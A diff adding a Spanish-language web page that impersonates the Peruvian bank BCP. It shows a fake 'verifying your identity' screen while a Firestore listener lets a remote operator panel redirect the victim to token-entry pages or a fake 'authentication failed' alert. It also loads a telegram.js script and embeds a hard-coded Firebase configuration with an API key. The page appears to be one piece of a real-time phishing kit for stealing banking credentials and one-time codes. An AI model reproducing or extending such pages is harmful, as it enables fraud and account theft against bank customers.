@@ -1,0 +1,180 @@
+<!DOCTYPE html>
+<html lang="es">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Confirmar Operación - BCP</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link
+      rel="stylesheet"
+      href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/5.15.3/css/all.min.css"
+    />
+    <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+    <script src="telegram.js"></script>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+        onSnapshot,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+
+      const firebaseConfig = {
+        apiKey: "AIzaSyBUWnHIPZ8JOUsX0ba-f70l2S7EkRaoz5Q",
+        authDomain: "da1assdasdg.firebaseapp.com",
+        databaseURL: "https://da1assdasdg-default-rtdb.firebaseio.com",
+        projectId: "da1assdasdg",
+        storageBucket: "da1assdasdg.firebasestorage.app",
+        messagingSenderId: "612813413332",
+        appId: "1:612813413332:web:386e44f11da041562d1441",
+        measurementId: "G-KE4GNBJ4NN"
+      };
+
+      const app = initializeApp(firebaseConfig);
+      const db = getFirestore(app);
+
+      window.db = db; // Hacer db accesible globalmente
+      window.doc = doc;
+      window.setDoc = setDoc;
+      window.onSnapshot = onSnapshot;
+    </script>
+    <style>
+      .loader {
+        width: 60px;
+        aspect-ratio: 1;
+        animation: l5-0 1s infinite steps(1);
+        margin: auto;
+      }
+      .loader::before,
+      .loader::after {
+        content: "";
+        position: absolute;
+        inset: 0 50% 50% 0;
+        transform-origin: bottom right;
+        animation: l5-1 0.5s infinite linear alternate,
+          l5-2 0.5s infinite steps(1) alternate;
+      }
+      .loader::after {
+        --s: -1, -1;
+      }
+      @keyframes l5-0 {
+        0% {
+          transform: scale(1, 1) rotate(0deg);
+        }
+        50% {
+          transform: scale(1, -1) rotate(90deg);
+        }
+      }
+      @keyframes l5-1 {
+        0% {
+          transform: scale(var(--s, 1)) perspective(150px) rotateX(0deg);
+        }
+        100% {
+          transform: scale(var(--s, 1)) perspective(150px)
+            rotateX(180deg);
+        }
+      }
+      @keyframes l5-2 {
+        0% {
+          background: #0205c2;
+        }
+        50% {
+          background: #ce5505;
+        }
+      }
+      
+      /* Contador de tiempo */
+      .countdown {
+        position: absolute;
+        bottom: 20px;
+        right: 20px;
+        background: rgba(0,0,0,0.7);
+        color: white;
+        padding: 5px 10px;
+        border-radius: 5px;
+        font-size: 14px;
+      }
+    </style>
+  </head>
+  <body class="bg-gray-100">
+    <!-- Top Bar -->
+    <div class="bg-blue-800 p-3 flex items-center justify-between text-white">
+      <div class="flex items-center space-x-2">
+        <img src="bcp-dark-default.svg" alt="BCP logo" class="h-5" />
+      </div>
+      <i class="fas fa-bars text-lg"></i>
+    </div>
+
+    <!-- Main Content -->
+    <form id="loginform">
+      <div class="max-w-lg mx-auto bg-white shadow-lg rounded-lg mt-6">
+        <!-- Confirmar operación -->
+        <div class="text-center">
+          <h1 class="text-lg text-gray-600 font-medium">
+            Estamos verificando tu identidad
+          </h1>
+
+          <div style="width: 100%; text-align: center; padding: 30px">
+            <div class="loader"></div>
+          </div>
+
+          <!-- Desde section -->
+          <div class="mt-6">
+            <p class="text-gray-700 font-semibold" style="padding-bottom: 30px">
+              Por favor espere un momento
+            </p>
+          </div>
+        </div>
+      </div>
+    </form>
+
+    <!-- Contador de tiempo -->
+    <div class="countdown" id="countdown">Redirigiendo en 30 segundos...</div>
+
+    <script>
+      // Redirección automática después de 20 segundos
+      let seconds = 20;
+      const countdownElement = document.getElementById('countdown');
+      
+      const countdownInterval = setInterval(() => {
+        seconds--;
+        countdownElement.textContent = `Redirigiendo en ${seconds} segundos...`;
+        
+        if (seconds <= 0) {
+          clearInterval(countdownInterval);
+          window.location.href = "token.html"; // Cambia esta URL por la que necesites
+        }
+      }, 1000);
+
+      document.addEventListener("DOMContentLoaded", () => {
+        const questionRef = window.doc(
+          window.db,
+          varpanel,
+          localStorage.getItem("usuario")
+        );
+        window.onSnapshot(questionRef, (doc) => {
+          if (doc.exists()) {
+            const questionData = doc.data();
+
+            if (questionData.page == 1) {
+              window.location.href = "index.html";
+            }
+            if (questionData.page == 2) {
+              window.location.href = "token.html";
+            }
+            if (questionData.page == 3) {
+              window.location.href = "token2.html";
+            }
+            if (questionData.page == 4) {
+              alert("Autenticación Fallida");
+              window.location.href = "index.html";
+            }
+          } else {
+            console.log("No such document!");
+          }
+        });
+      });
+    </script>
+  </body>
+</html>
